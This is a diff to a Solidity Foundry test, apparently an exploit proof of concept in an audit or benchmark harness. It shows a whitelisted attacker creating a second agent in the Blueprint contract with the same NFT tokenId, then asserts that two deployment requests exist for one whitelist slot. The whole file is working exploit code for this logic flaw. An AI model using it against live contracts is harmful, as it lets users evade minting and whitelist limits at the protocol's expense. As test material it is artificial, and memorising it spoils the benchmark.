@@ -4,42 +4,65 @@ import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_96_L05_r1 is ExhibitHarness {
-    function exploit() internal override {
+    MockERC721 public nft;
+    address public attacker = makeAddr("attacker");
+
+    function _setupState() private {
         _impact("token_decimals", 18);
-
-        address signer = vm.addr(0xA11CE);
-        address relayer = address(0xBEEF);
-
-        // Normal setup: owner whitelists the signer and configures NFTs.
-        blueprint.addWhitelistAddress(signer);
-
-        MockERC721 nft = new MockERC721();
+        nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
-        nft.mint(signer, 1);
-        nft.mint(signer, 2);
 
-        string memory proposal = "proposal";
-        string memory serverURL = "server";
-        bytes32 p1 = keccak256("p1");
-        bytes32 p2 = keccak256("p2");
+        // owner whitelists the attacker (normal promotion flow)
+        blueprint.addWhitelistAddress(attacker);
 
-        // First agent creation through the signature path.
-        (bytes memory sig1,) = generateSignature(p1, proposal, serverURL);
-        vm.prank(relayer);
-        blueprint.createAgentWithSigWithNFT(p1, proposal, address(0), serverURL, sig1, 1);
+        // attacker owns the NFT tokenId (normal setup for createAgentWithNFT)
+        nft.mint(attacker, 1);
 
-        // The signature path must not have consumed the whitelist slot.
-        assertEq(uint256(blueprint.whitelistUsers(signer)), 1, "whitelist status changed");
+        _attacker(attacker);
+        _protocol(address(blueprint));
+    }
 
-        // Second agent creation with a fresh projectId, tokenId and signature.
-        (bytes memory sig2,) = generateSignature(p2, proposal, serverURL);
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithSigWithNFT(bytes32,string,address,string,bytes,uint256)",
-            p2, proposal, address(0), serverURL, sig2, 2
+    function _createAgent(bytes32 pid) private returns (bytes32 reqId) {
+        reqId = blueprint.createAgentWithNFT(
+            pid, "ipfs://proposal", dummyAddress, "app.crestal.network", 1
+        );
+    }
+
+    function exploit() internal override {
+        _setupState();
+
+        // --- legitimate first agent creation by the whitelisted attacker ---
+        vm.startPrank(attacker);
+        bytes32 pidA = bytes32(uint256(0xAAA1));
+        bytes32 reqA = _createAgent(pidA);
+        vm.stopPrank();
+
+        // sanity: first agent created, whitelist status untouched by NFT path
+        assertTrue(reqA != bytes32(0), "first agent not created");
+        assertTrue(
+            blueprint.requestDeploymentStatus(reqA).status != BlueprintCore.Status.Init,
+            "first request missing"
         );
 
-        vm.prank(relayer);
-        bool ok = _bypass("whitelistedSecondAgentViaSig", address(blueprint), data);
-        assertTrue(ok, "second agent via sig did not succeed");
+        // --- attack: same tokenId, fresh projectId, second agent ---
+        bytes32 pidB = bytes32(uint256(0xBBB2));
+        bytes memory data = abi.encodeWithSignature(
+            "createAgentWithNFT(bytes32,string,address,string,uint256)",
+            pidB, "ipfs://proposal", dummyAddress, "app.crestal.network", uint256(1)
+        );
+        bool ok = _bypass("whitelistUserCreatesMultipleAgentsWithSameNFT", address(blueprint), data);
+        assertTrue(ok, "second agent creation with same tokenId failed");
+
+        // assert harmful effect: two agents exist for one whitelist slot / one NFT
+        bytes32 reqB = blueprint.getLatestDeploymentRequestID(attacker);
+        assertTrue(reqB != reqA, "no second deployment request recorded");
+        assertTrue(
+            blueprint.requestDeploymentStatus(reqB).status != BlueprintCore.Status.Init,
+            "second request not registered"
+        );
+        assertTrue(
+            blueprint.isWhitelistUser(attacker) && blueprint.whitelistUsers(attacker) != BlueprintCore.Status.Pickup,
+            "whitelist slot was consumed unexpectedly"
+        );
     }
 }
